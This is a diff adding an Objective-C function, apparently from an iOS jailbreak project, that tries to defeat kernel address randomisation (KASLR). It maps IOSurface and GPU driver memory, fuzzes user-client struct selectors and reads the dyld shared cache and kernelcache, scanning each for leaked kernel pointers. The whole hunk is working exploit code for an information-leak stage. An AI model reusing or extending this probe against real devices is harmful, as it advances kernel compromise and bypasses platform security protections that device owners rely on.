@@ -53870,3 +53870,420 @@ void iosurface_multi_kaslr_probe(ISRLogBlock log, ISRDoneBlock done) {
         done(results);
     });
 }
+
+#pragma mark - JB84: Advanced KASLR (IOSurface MapMem + GPU + fd leak cache)
+
+void iosurface_advanced_kaslr(ISRLogBlock log, ISRDoneBlock done) {
+    dispatch_async(dispatch_get_global_queue(0, 0), ^{
+        log(@"JB84: === Advanced KASLR Probe ===");
+        log(@"JB84: Vector A: IOSurface+MapMemory, B: GPU MapMem, C: fd leak cache");
+
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        int total_kptrs = 0;
+        uint64_t best_leaked = 0;
+
+        unsigned int *p_task = (unsigned int *)dlsym(RTLD_DEFAULT, "mach_task_self_");
+        unsigned int task = *p_task;
+
+        typedef void *(*IOServiceMatchingFn)(const char *);
+        typedef int (*IOServiceGetMatchingServicesFn)(unsigned int, void *, unsigned int *);
+        typedef int (*IOServiceOpenFn)(unsigned int, unsigned int, unsigned int, unsigned int *);
+        typedef int (*IOServiceCloseFn)(unsigned int);
+        typedef int (*IOConnectMapMemory64Fn)(unsigned int, uint32_t, unsigned int, uint64_t *, uint64_t *, uint32_t);
+        typedef int (*IOObjectReleaseFn)(unsigned int);
+        typedef unsigned int (*IOIteratorNextFn)(unsigned int);
+        typedef int (*IOConnectCallStructFn)(unsigned int, uint32_t, const void *, size_t, void *, size_t *);
+
+        void *iokit = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW);
+        IOServiceMatchingFn sym_matching = dlsym(iokit, "IOServiceMatching");
+        IOServiceGetMatchingServicesFn sym_getm = dlsym(iokit, "IOServiceGetMatchingServices");
+        IOServiceOpenFn sym_open = dlsym(iokit, "IOServiceOpen");
+        IOServiceCloseFn sym_close = dlsym(iokit, "IOServiceClose");
+        IOConnectMapMemory64Fn sym_map = dlsym(iokit, "IOConnectMapMemory64");
+        IOObjectReleaseFn sym_rel = dlsym(iokit, "IOObjectRelease");
+        IOIteratorNextFn sym_next = dlsym(iokit, "IOIteratorNext");
+        IOConnectCallStructFn sym_struct = dlsym(iokit, "IOConnectCallStructMethod");
+
+        typedef void *(*IOSurfaceCreateFn)(void *);
+        typedef uint32_t (*IOSurfaceGetIDFn)(void *);
+        IOSurfaceCreateFn sym_screate = dlsym(RTLD_DEFAULT, "IOSurfaceCreate");
+        IOSurfaceGetIDFn sym_sgetid = dlsym(RTLD_DEFAULT, "IOSurfaceGetID");
+
+        log([NSString stringWithFormat:@"JB84: Symbols: iokit=%p map=%p struct=%p screate=%p", iokit, sym_map, sym_struct, sym_screate]);
+
+        // =====================================================================
+        // VECTOR A: Create IOSurface, then IOConnectMapMemory64 + struct calls
+        // =====================================================================
+        log(@"JB84: === Vector A: IOSurface + MapMemory ===");
+
+        int pA_maps = 0;
+        int pA_kptrs = 0;
+
+        if (sym_screate && sym_matching && sym_getm && sym_open && sym_map) {
+            NSDictionary *props = @{
+                @"IOSurfaceWidth": @(64),
+                @"IOSurfaceHeight": @(64),
+                @"IOSurfaceBytesPerElement": @(4),
+                @"IOSurfacePixelFormat": @(0x42475241),
+            };
+            void *surface = sym_screate((__bridge void *)props);
+            uint32_t surfID = 0;
+            if (surface && sym_sgetid) {
+                surfID = sym_sgetid(surface);
+                log([NSString stringWithFormat:@"JB84-A: IOSurface created, ID=%u", surfID]);
+                results[@"surfaceID"] = @(surfID);
+            } else {
+                log(@"JB84-A: IOSurfaceCreate FAILED");
+            }
+
+            void *md = sym_matching("IOSurfaceRoot");
+            unsigned int svc = 0;
+            unsigned int iter = 0;
+            unsigned int conn = 0;
+
+            if (md) {
+                int kr = sym_getm(0, md, &iter);
+                if (kr == 0 && iter) {
+                    svc = sym_next(iter);
+                    sym_rel(iter);
+                }
+            }
+
+            if (svc) {
+                int oret = sym_open(svc, task, 0, &conn);
+                sym_rel(svc);
+                log([NSString stringWithFormat:@"JB84-A: IOServiceOpen=%d conn=%u", oret, conn]);
+
+                if (oret == 0 && conn) {
+                    for (uint32_t memType = 0; memType < 16 && !isr_stopped(); memType++) {
+                        uint64_t addr = 0;
+                        uint64_t size = 0;
+                        int mkr = sym_map(conn, memType, task, &addr, &size, 0);
+                        if (mkr == 0 && addr != 0) {
+                            pA_maps++;
+                            log([NSString stringWithFormat:@"JB84-A: MapMemory type=%u MAPPED addr=0x%llx size=%llu", memType, addr, size]);
+                            results[[NSString stringWithFormat:@"map_%u_addr", memType]] = [NSString stringWithFormat:@"0x%llx", addr];
+                            results[[NSString stringWithFormat:@"map_%u_size", memType]] = @(size);
+
+                            uint64_t *scan = (uint64_t *)(uintptr_t)addr;
+                            uint64_t scanWords = size / 8;
+                            if (scanWords > 4096) scanWords = 4096;
+                            for (uint64_t w = 0; w < scanWords; w++) {
+                                uint64_t val = scan[w];
+                                if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                    pA_kptrs++;
+                                    total_kptrs++;
+                                    if (!best_leaked) best_leaked = val;
+                                    log([NSString stringWithFormat:@"JB84-A: KPTR at map[%u]+0x%llx = 0x%llx", memType, w*8, val]);
+                                }
+                            }
+                        } else {
+                            log([NSString stringWithFormat:@"JB84-A: MapMemory type=%u kr=0x%x", memType, mkr]);
+                        }
+                    }
+
+                    if (sym_struct && surfID && !isr_stopped()) {
+                        log(@"JB84-A: Probing IOConnectCallStructMethod for surface info...");
+                        uint64_t inbuf[4] = {surfID, 0, 0, 0};
+                        for (uint32_t sel = 0; sel < 16 && !isr_stopped(); sel++) {
+                            uint8_t outbuf[4096];
+                            memset(outbuf, 0, sizeof(outbuf));
+                            size_t outsize = sizeof(outbuf);
+                            int sr = sym_struct(conn, sel, inbuf, sizeof(inbuf), outbuf, &outsize);
+                            if (sr == 0 && outsize > 0) {
+                                log([NSString stringWithFormat:@"JB84-A: sel%u returned %zu bytes", sel, outsize]);
+                                uint64_t *words = (uint64_t *)outbuf;
+                                for (size_t i = 0; i < outsize / 8; i++) {
+                                    uint64_t val = words[i];
+                                    if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                        pA_kptrs++;
+                                        total_kptrs++;
+                                        if (!best_leaked) best_leaked = val;
+                                        log([NSString stringWithFormat:@"JB84-A: KPTR sel%u+0x%zx = 0x%llx", sel, i*8, val]);
+                                    }
+                                }
+                            }
+                        }
+                    }
+
+                    sym_close(conn);
+                }
+            }
+
+            typedef void (*CFReleaseFn)(void *);
+            CFReleaseFn sym_cfr = dlsym(RTLD_DEFAULT, "CFRelease");
+            if (surface && sym_cfr) sym_cfr(surface);
+        } else {
+            log(@"JB84-A: Missing symbols, skipped");
+        }
+
+        results[@"vecA_maps"] = @(pA_maps);
+        results[@"vecA_kptrs"] = @(pA_kptrs);
+        log([NSString stringWithFormat:@"JB84-A: Done. maps=%d kptrs=%d", pA_maps, pA_kptrs]);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // =====================================================================
+        // VECTOR B: GPU Driver MapMemory (AGXAccelerator / IOGPU)
+        // =====================================================================
+        log(@"JB84: === Vector B: GPU Driver MapMemory ===");
+
+        int pB_maps = 0;
+        int pB_kptrs = 0;
+
+        if (sym_matching && sym_getm && sym_open && sym_map) {
+            const char *gpu_names[] = {
+                "AGXAccelerator",
+                "AGXAcceleratorG14P",
+                "IOGPU",
+                "IOGPUDevice",
+                "AGXFamilyAccelerator",
+                "AppleM1ScalerCSCDriver",
+                "IOMobileGraphicsFamily",
+                NULL
+            };
+
+            for (int gi = 0; gpu_names[gi] && !isr_stopped(); gi++) {
+                const char *sname = gpu_names[gi];
+                void *gmd = sym_matching(sname);
+                if (!gmd) continue;
+
+                unsigned int giter = 0;
+                int gkr = sym_getm(0, gmd, &giter);
+                if (gkr != 0 || !giter) {
+                    log([NSString stringWithFormat:@"JB84-B: %s not found", sname]);
+                    continue;
+                }
+
+                unsigned int gsvc = sym_next(giter);
+                sym_rel(giter);
+                if (!gsvc) continue;
+
+                unsigned int gconn = 0;
+                int goret = sym_open(gsvc, task, 0, &gconn);
+                sym_rel(gsvc);
+
+                if (goret != 0 || !gconn) {
+                    log([NSString stringWithFormat:@"JB84-B: %s open failed=%d", sname, goret]);
+                    continue;
+                }
+
+                log([NSString stringWithFormat:@"JB84-B: %s opened conn=%u", sname, gconn]);
+
+                for (uint32_t memType = 0; memType < 32 && !isr_stopped(); memType++) {
+                    uint64_t addr = 0;
+                    uint64_t size = 0;
+                    int mkr = sym_map(gconn, memType, task, &addr, &size, 0);
+                    if (mkr == 0 && addr != 0) {
+                        pB_maps++;
+                        log([NSString stringWithFormat:@"JB84-B: %s map[%u] MAPPED addr=0x%llx size=%llu", sname, memType, addr, size]);
+                        NSString *rkey = [NSString stringWithFormat:@"gpu_%s_%u_addr", sname, memType];
+                        results[rkey] = [NSString stringWithFormat:@"0x%llx", addr];
+
+                        uint64_t *scan = (uint64_t *)(uintptr_t)addr;
+                        uint64_t scanWords = size / 8;
+                        if (scanWords > 8192) scanWords = 8192;
+                        for (uint64_t w = 0; w < scanWords; w++) {
+                            uint64_t val = scan[w];
+                            if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                pB_kptrs++;
+                                total_kptrs++;
+                                if (!best_leaked) best_leaked = val;
+                                log([NSString stringWithFormat:@"JB84-B: GPU KPTR %s[%u]+0x%llx = 0x%llx", sname, memType, w*8, val]);
+                            }
+                        }
+                    }
+                }
+
+                if (sym_struct && !isr_stopped()) {
+                    for (uint32_t sel = 0; sel < 8; sel++) {
+                        uint8_t outbuf[1024];
+                        memset(outbuf, 0, sizeof(outbuf));
+                        size_t outsize = sizeof(outbuf);
+                        int sr = sym_struct(gconn, sel, NULL, 0, outbuf, &outsize);
+                        if (sr == 0 && outsize > 0) {
+                            uint64_t *words = (uint64_t *)outbuf;
+                            for (size_t i = 0; i < outsize / 8; i++) {
+                                uint64_t val = words[i];
+                                if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                    pB_kptrs++;
+                                    total_kptrs++;
+                                    if (!best_leaked) best_leaked = val;
+                                    log([NSString stringWithFormat:@"JB84-B: GPU struct sel%u+0x%zx = 0x%llx", sel, i*8, val]);
+                                }
+                            }
+                        }
+                    }
+                }
+
+                sym_close(gconn);
+            }
+        } else {
+            log(@"JB84-B: Missing symbols, skipped");
+        }
+
+        results[@"vecB_maps"] = @(pB_maps);
+        results[@"vecB_kptrs"] = @(pB_kptrs);
+        log([NSString stringWithFormat:@"JB84-B: Done. maps=%d kptrs=%d", pB_maps, pB_kptrs]);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // =====================================================================
+        // VECTOR C: fd leak for dyld_shared_cache + thorough dyld scan
+        // =====================================================================
+        log(@"JB84: === Vector C: fd leak for dyld_shared_cache ===");
+
+        int pC_fds = 0;
+        int pC_kptrs = 0;
+
+        const char *cache_paths[] = {
+            "/System/Library/dyld/dyld_shared_cache_arm64e",
+            "/System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64e",
+            "/private/var/db/dyld/dyld_shared_cache_arm64e",
+            "/System/Library/dyld/dyld_shared_cache_arm64",
+            "/System/Cryptexes/OS/System/Library/dyld/dyld_shared_cache_arm64e",
+            "/System/Library/Caches/com.apple.dyld/dyld_shared_cache_arm64e.01",
+            "/usr/lib/dyld",
+            "/System/Library/Caches/com.apple.kernelcaches/kernelcache",
+            NULL
+        };
+
+        for (int ci = 0; cache_paths[ci] && !isr_stopped(); ci++) {
+            const char *path = cache_paths[ci];
+            int fd = open(path, O_RDONLY);
+            if (fd >= 0) {
+                pC_fds++;
+                struct stat st;
+                fstat(fd, &st);
+                log([NSString stringWithFormat:@"JB84-C: OPEN %s fd=%d size=%lld", path, fd, (long long)st.st_size]);
+                results[[NSString stringWithFormat:@"cache_%d_path", ci]] = [NSString stringWithUTF8String:path];
+                results[[NSString stringWithFormat:@"cache_%d_size", ci]] = @(st.st_size);
+
+                uint8_t header[4096];
+                ssize_t rd = read(fd, header, sizeof(header));
+                if (rd > 0) {
+                    log([NSString stringWithFormat:@"JB84-C: Read %zd bytes from %s", rd, path]);
+
+                    if (rd >= 16 && memcmp(header, "dyld_v1", 7) == 0) {
+                        log(@"JB84-C: dyld_shared_cache FOUND! magic=dyld_v1");
+                        results[@"cache_found"] = @YES;
+
+                        if (rd >= 0x148) {
+                            uint64_t *hdr64 = (uint64_t *)header;
+                            for (int hi = 0; hi < rd / 8; hi++) {
+                                uint64_t val = hdr64[hi];
+                                if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                    pC_kptrs++;
+                                    total_kptrs++;
+                                    if (!best_leaked) best_leaked = val;
+                                    log([NSString stringWithFormat:@"JB84-C: KPTR in cache hdr +0x%x = 0x%llx", hi*8, val]);
+                                }
+                            }
+                        }
+
+                        if (rd >= 0x140) {
+                            uint64_t slideOff = *(uint64_t *)(header + 0x138);
+                            uint64_t slideSz = *(uint64_t *)(header + 0x140);
+                            log([NSString stringWithFormat:@"JB84-C: slideInfo offset=0x%llx size=0x%llx", slideOff, slideSz]);
+                            if (slideOff > 0 && slideSz > 0 && slideSz < 0x10000) {
+                                uint8_t *slideBuf = (uint8_t *)malloc((size_t)slideSz);
+                                if (slideBuf) {
+                                    lseek(fd, (off_t)slideOff, SEEK_SET);
+                                    ssize_t srd = read(fd, slideBuf, (size_t)slideSz);
+                                    if (srd > 0) {
+                                        uint64_t *sw = (uint64_t *)slideBuf;
+                                        for (size_t si = 0; si < (size_t)srd / 8; si++) {
+                                            uint64_t val = sw[si];
+                                            if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                                pC_kptrs++;
+                                                total_kptrs++;
+                                                if (!best_leaked) best_leaked = val;
+                                                log([NSString stringWithFormat:@"JB84-C: KPTR slideInfo+0x%zx = 0x%llx", si*8, val]);
+                                            }
+                                        }
+                                    }
+                                    free(slideBuf);
+                                }
+                            }
+                        }
+                    } else if (rd >= 4) {
+                        uint32_t magic = *(uint32_t *)header;
+                        const char *mtype = "unknown";
+                        if (magic == 0xFEEDFACF) mtype = "MachO64";
+                        else if (magic == 0xFEEDFACE) mtype = "MachO32";
+                        else if (magic == 0xBEBAFECA) mtype = "FatBinary";
+                        log([NSString stringWithFormat:@"JB84-C: %s type=%s magic=0x%x", path, mtype, magic]);
+
+                        uint64_t *words = (uint64_t *)header;
+                        for (int hi = 0; hi < rd / 8; hi++) {
+                            uint64_t val = words[hi];
+                            if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                pC_kptrs++;
+                                total_kptrs++;
+                                if (!best_leaked) best_leaked = val;
+                                log([NSString stringWithFormat:@"JB84-C: KPTR in %s +0x%x = 0x%llx", path, hi*8, val]);
+                            }
+                        }
+                    }
+                }
+                close(fd);
+            } else {
+                log([NSString stringWithFormat:@"JB84-C: %s = DENIED (%d)", path, errno]);
+            }
+        }
+
+        if (!isr_stopped()) {
+            int dyld_fd = open("/usr/lib/dyld", O_RDONLY);
+            if (dyld_fd >= 0) {
+                struct stat dst;
+                fstat(dyld_fd, &dst);
+                log([NSString stringWithFormat:@"JB84-C: /usr/lib/dyld open, size=%lld", (long long)dst.st_size]);
+
+                size_t readSz = (size_t)dst.st_size;
+                if (readSz > 262144) readSz = 262144;
+                uint8_t *dyldBuf = (uint8_t *)malloc(readSz);
+                if (dyldBuf) {
+                    ssize_t rd = read(dyld_fd, dyldBuf, readSz);
+                    if (rd > 0) {
+                        log([NSString stringWithFormat:@"JB84-C: Read %zd bytes from dyld", rd]);
+                        int dyld_kptrs = 0;
+                        uint64_t *words = (uint64_t *)dyldBuf;
+                        for (size_t i = 0; i < (size_t)rd / 8 && dyld_kptrs < 50; i++) {
+                            uint64_t val = words[i];
+                            if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                                dyld_kptrs++;
+                                total_kptrs++;
+                                if (!best_leaked) best_leaked = val;
+                                log([NSString stringWithFormat:@"JB84-C: dyld KPTR +0x%zx = 0x%llx", i*8, val]);
+                            }
+                        }
+                        log([NSString stringWithFormat:@"JB84-C: dyld scan done, kptrs=%d", dyld_kptrs]);
+                    }
+                    free(dyldBuf);
+                }
+                close(dyld_fd);
+            }
+        }
+
+        results[@"vecC_fds"] = @(pC_fds);
+        results[@"vecC_kptrs"] = @(pC_kptrs);
+        log([NSString stringWithFormat:@"JB84-C: Done. fds=%d kptrs=%d", pC_fds, pC_kptrs]);
+
+        // =====================================================================
+        // VERDICT
+        // =====================================================================
+        NSString *verdict;
+        if (total_kptrs > 0) {
+            verdict = [NSString stringWithFormat:@"KASLR_%d_kptrs_A%d_B%d_C%d", total_kptrs, pA_kptrs, pB_kptrs, pC_kptrs];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_KASLR_A%d_B%d_C%d", pA_maps, pB_maps, pC_fds];
+        }
+
+        results[@"verdict"] = verdict;
+        results[@"total_kptrs"] = @(total_kptrs);
+        if (best_leaked) results[@"leaked"] = [NSString stringWithFormat:@"0x%llx", best_leaked];
+        log([NSString stringWithFormat:@"JB84: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB84-kaslr-checkpoint.json", results);
+        done(results);
+    });
+}
